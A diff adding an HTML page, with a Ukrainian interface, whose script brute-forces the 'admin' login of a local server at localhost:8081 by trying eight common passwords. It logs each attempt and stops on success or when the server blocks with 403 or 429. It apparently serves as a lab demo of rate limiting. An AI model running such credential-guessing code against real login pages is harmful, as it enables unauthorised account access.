@@ -1,0 +1,74 @@
+<!DOCTYPE html>
+<html lang="uk">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Brute Force Attacker</title>
+    <style>
+        body { font-family: sans-serif; padding: 20px; background-color: #fce4e4; }
+        .btn { padding: 10px 20px; font-size: 16px; cursor: pointer; background: red; color: white; border: none; }
+        #log { margin-top: 20px; height: 300px; overflow-y: auto; background: #333; color: lime; padding: 10px; font-family: monospace; }
+        .found { color: yellow; font-weight: bold; font-size: 18px; }
+    </style>
+</head>
+<body>
+    <h1>Атакуючий клієнт (Brute Force)</h1>
+    <p>Цей скрипт спробує підібрати пароль для користувача "admin".</p>
+    
+    <button class="btn" id="startBtn" onclick="startAttack()">🔥 Почати Перебір</button>
+    
+    <div id="log"></div>
+
+    <script>
+        const passwords = ["1111", "0000", "admin", "qwerty", "123", "password", "12345", "1234"];
+        const logEl = document.getElementById('log');
+
+        function addLog(msg, isFound = false) {
+            const div = document.createElement('div');
+            div.textContent = `[${new Date().toLocaleTimeString()}] ${msg}`;
+            if (isFound) div.className = 'found';
+            logEl.prepend(div);
+        }
+
+        async function attack() {
+            document.getElementById('startBtn').disabled = true;
+            addLog("Початок brute force атаки...");
+            
+            for (let p of passwords) {
+                addLog(`Спроба пароля: ${p}...`);
+                try {
+                    let res = await fetch("http://localhost:8081/login", {
+                        method: "POST",
+                        headers: {"Content-Type": "application/x-www-form-urlencoded"},
+                        body: `login=admin&password=${p}`
+                    });
+
+                    let text = await res.text();
+
+                    if (res.status === 403 || res.status === 429) {
+                        addLog(`❌ Сервер заблокував запити! Статус: ${res.status}`);
+                        break;
+                    }
+
+                    if (text.includes("Welcome")) {
+                        addLog(`🔥 УСПІХ! Знайдено пароль: ${p}`, true);
+                        break;
+                    } else {
+                        addLog(`Невдача для: ${p}`);
+                    }
+                } catch (err) {
+                    addLog(`Помилка з'єднання: ${err.message}`);
+                    break;
+                }
+            }
+            addLog("Перебір завершено.");
+            document.getElementById('startBtn').disabled = false;
+        }
+
+        function startAttack() {
+            logEl.innerHTML = "";
+            attack();
+        }
+    </script>
+</body>
+</html>
